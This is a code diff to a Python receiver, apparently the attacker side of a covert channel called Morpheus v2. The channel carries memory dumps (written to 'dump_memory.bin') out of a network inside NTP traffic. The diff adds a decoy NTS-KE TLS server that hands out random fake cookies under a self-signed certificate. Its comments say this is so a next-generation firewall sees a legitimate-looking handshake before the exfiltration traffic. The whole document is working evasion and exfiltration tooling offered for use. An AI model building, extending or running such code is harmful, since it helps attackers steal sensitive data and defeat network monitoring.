@@ -17,6 +17,11 @@ import zlib
 import logging
 import time
 import argparse
+import os
+import ssl
+import threading
+import subprocess
+import tempfile
 
 # --- Configuration ---
 BLOCK_K = 16
@@ -381,6 +386,86 @@ def run_receiver(host, port, output_file, key_hex, base_timeout=BASE_TIMEOUT):
             with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
                 s.sendto(fb, (sender_addr[0], FEEDBACK_PORT))
 
+# =======================
+#   NTS-KE SERVER (RFC 8915 §4)
+# =======================
+# TLS server on port 4460 — provides real NTS cookies to client
+# so NGFW sees a legitimate NTS-KE handshake before NTP traffic
+
+NTS_KE_PORT = 4460
+NTS_NUM_COOKIES = 8
+
+def generate_self_signed_cert(certfile, keyfile):
+    """Generate a self-signed cert via openssl CLI."""
+    subprocess.run([
+        'openssl', 'req', '-x509', '-newkey', 'rsa:2048',
+        '-keyout', keyfile, '-out', certfile,
+        '-days', '365', '-nodes', '-subj', '/CN=ntp.pool.local',
+    ], capture_output=True, check=True)
+
+def handle_nts_ke_client(conn, addr):
+    """Handle one NTS-KE client: read request, send cookies."""
+    try:
+        data = conn.recv(4096)
+        if len(data) < 4:
+            return
+
+        resp = bytearray()
+        # Next Protocol Negotiation: NTPv4 (critical)
+        resp += struct.pack('>HH', 0x8001, 2) + b'\x00\x00'
+        # AEAD Algorithm: AEAD_AES_SIV_CMAC_256 = 15
+        resp += struct.pack('>HH', 0x0004, 2) + b'\x00\x0f'
+        # 8 cookies (opaque, 108 bytes each — realistic size)
+        for _ in range(NTS_NUM_COOKIES):
+            cookie = os.urandom(108)
+            resp += struct.pack('>HH', 0x0005, len(cookie)) + cookie
+        # End of Message (critical)
+        resp += struct.pack('>HH', 0x8000, 0)
+
+        conn.sendall(resp)
+        logging.info(f"NTS-KE: sent {NTS_NUM_COOKIES} cookies to {addr[0]}")
+    except Exception as e:
+        logging.debug(f"NTS-KE client error: {e}")
+    finally:
+        conn.close()
+
+def run_nts_ke_server(host, certfile=None, keyfile=None):
+    """Run NTS-KE TLS server on port 4460 (background thread)."""
+    tmpdir = tempfile.mkdtemp(prefix='morpheus_nts_')
+    if not certfile:
+        certfile = os.path.join(tmpdir, 'nts.pem')
+        keyfile = os.path.join(tmpdir, 'nts.key')
+        try:
+            generate_self_signed_cert(certfile, keyfile)
+            logging.info(f"NTS-KE: generated self-signed cert")
+        except Exception as e:
+            logging.warning(f"NTS-KE: cert generation failed ({e}), NTS-KE disabled")
+            return
+
+    ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+    ctx.load_cert_chain(certfile, keyfile)
+
+    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    try:
+        srv.bind((host, NTS_KE_PORT))
+    except Exception as e:
+        logging.warning(f"NTS-KE: bind {NTS_KE_PORT} failed ({e}), NTS-KE disabled")
+        return
+    srv.listen(5)
+    logging.info(f"NTS-KE: TLS server on {host}:{NTS_KE_PORT}")
+
+    while True:
+        try:
+            raw_conn, addr = srv.accept()
+            conn = ctx.wrap_socket(raw_conn, server_side=True)
+            threading.Thread(target=handle_nts_ke_client, args=(conn, addr), daemon=True).start()
+        except ssl.SSLError:
+            pass
+        except Exception as e:
+            logging.debug(f"NTS-KE accept error: {e}")
+
+
 if __name__ == '__main__':
     p = argparse.ArgumentParser(description='Morpheus v2 NTP receiver')
     p.add_argument('--host', default='0.0.0.0')
@@ -388,5 +473,14 @@ if __name__ == '__main__':
     p.add_argument('--output', default='dump_memory.bin')
     p.add_argument('--key', required=True, help='64-char hex key (same as client)')
     p.add_argument('--timeout', type=int, default=BASE_TIMEOUT)
+    p.add_argument('--no-nts', action='store_true', help='disable NTS-KE server')
+    p.add_argument('--nts-cert', help='TLS cert for NTS-KE (auto-generated if omitted)')
+    p.add_argument('--nts-key', help='TLS key for NTS-KE')
     args = p.parse_args()
+
+    if not args.no_nts:
+        t = threading.Thread(target=run_nts_ke_server,
+                           args=(args.host, args.nts_cert, args.nts_key), daemon=True)
+        t.start()
+
     run_receiver(args.host, args.port, args.output, args.key, args.timeout)
